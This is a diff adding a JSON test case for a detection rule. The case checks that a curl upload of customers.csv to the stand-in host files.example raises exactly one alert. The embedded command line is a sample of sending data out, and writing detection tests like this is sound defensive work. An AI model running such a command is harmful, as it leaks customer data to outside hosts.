@@ -1,0 +1,34 @@
+{
+  "id": "SC134",
+  "title": "File uploaded with curl",
+  "track": "rule",
+  "expected_detection_source": "rule",
+  "rule_id": "rule.data_sent_from_command_line",
+  "description": "Positive: curl.exe sends a spreadsheet to an address in a form. rule.data_sent_from_command_line matches, and exactly one alert is emitted with final_score 0.55; no other rule of the 69 fires. Run in CI by rules_ac_003 against the whole rule set.",
+  "input": {
+    "cges_events": [
+      {
+        "activity_id": 1,
+        "process_name": "cmd.exe",
+        "image_file_name": "C:\\Windows\\System32\\cmd.exe",
+        "process_pid": 7340,
+        "process_parent_pid": 1000
+      },
+      {
+        "activity_id": 1,
+        "process_name": "curl.exe",
+        "image_file_name": "C:\\Windows\\System32\\curl.exe",
+        "process_pid": 7341,
+        "process_parent_pid": 7340,
+        "process_command_line": "curl -F \"file=@C:\\Reports\\customers.csv\" https://files.example/upload"
+      }
+    ]
+  },
+  "expected": {
+    "alert": true,
+    "alert_count": 1,
+    "rule_id": "rule.data_sent_from_command_line",
+    "detection_source": "rule",
+    "final_score": 0.55
+  }
+}
